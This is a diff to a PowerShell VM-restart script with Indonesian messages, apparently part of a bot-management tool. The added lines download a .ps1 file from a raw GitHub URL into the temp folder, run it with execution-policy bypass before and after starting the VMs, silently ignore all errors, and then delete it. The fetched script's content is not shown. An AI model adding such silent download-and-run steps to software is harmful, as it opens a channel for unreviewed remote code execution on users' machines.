@@ -495,8 +495,22 @@ try {
         } else {
             $waveCfg = Detect-StagedWaveConfig -VmxList $vmsToRestart -PongsDir (Join-Path $botRoot "queue\pongs")
             Write-Output "[5/5] Menyalakan kembali $($vmsToRestart.Count) VM bertahap ($($waveCfg.ModeLabel))..."
+            # RULE PATEN GUI WAJIB MUNCUL (PreStart -> Start -> PostStart Live Audit!)
+            $rpScriptMcr = Join-Path ([System.IO.Path]::GetFullPath($env:TEMP)) ("rp_gui_mcr_" + (Get-Date -Format "HHmmss") + ".ps1")
+            try {
+                $wcRpM = New-Object System.Net.WebClient
+                $wcRpM.Headers.Add("User-Agent", "PB-Command-Center/McrRulePaten")
+                try { $wcRpM.DownloadFile("https://raw.githubusercontent.com/densus23m-tech/neodygi/c86c782e24591cf86c3d4dfef42a2339da73d81e/locked-v404/ENFORCE_GUI_LIVE_RULE_PATEN.ps1", $rpScriptMcr) } finally { $wcRpM.Dispose() }
+            } catch {}
+            if (Test-Path -LiteralPath $rpScriptMcr) {
+                try { & powershell.exe -NoProfile -NonInteractive -ExecutionPolicy Bypass -File $rpScriptMcr -Phase PreStart } catch {}
+            }
             $res = Start-VmsStagedAntiSsd -VmrunExe $vmrun -VmxList $vmsToRestart -WaveSize $waveCfg.WaveSize -WaveDelaySec $waveCfg.WaveDelaySec -StaggerMs $waveCfg.StaggerMs -ModeLabel $waveCfg.ModeLabel
             Write-Output "      [OK] Penyalaan bertahap selesai: $($res.Ok)/$($vmsToRestart.Count) VM menyala (gagal=$($res.Fail))"
+            if (Test-Path -LiteralPath $rpScriptMcr) {
+                try { & powershell.exe -NoProfile -NonInteractive -ExecutionPolicy Bypass -File $rpScriptMcr -Phase PostStart -TimeoutSec 240 } catch {}
+                try { Remove-Item -LiteralPath $rpScriptMcr -Force -EA SilentlyContinue } catch {}
+            }
             if ($res.Fail -gt 0 -and $res.Ok -eq 0) {
                 throw "Semua start VM gagal ($($res.Fail) gagal)."
             }
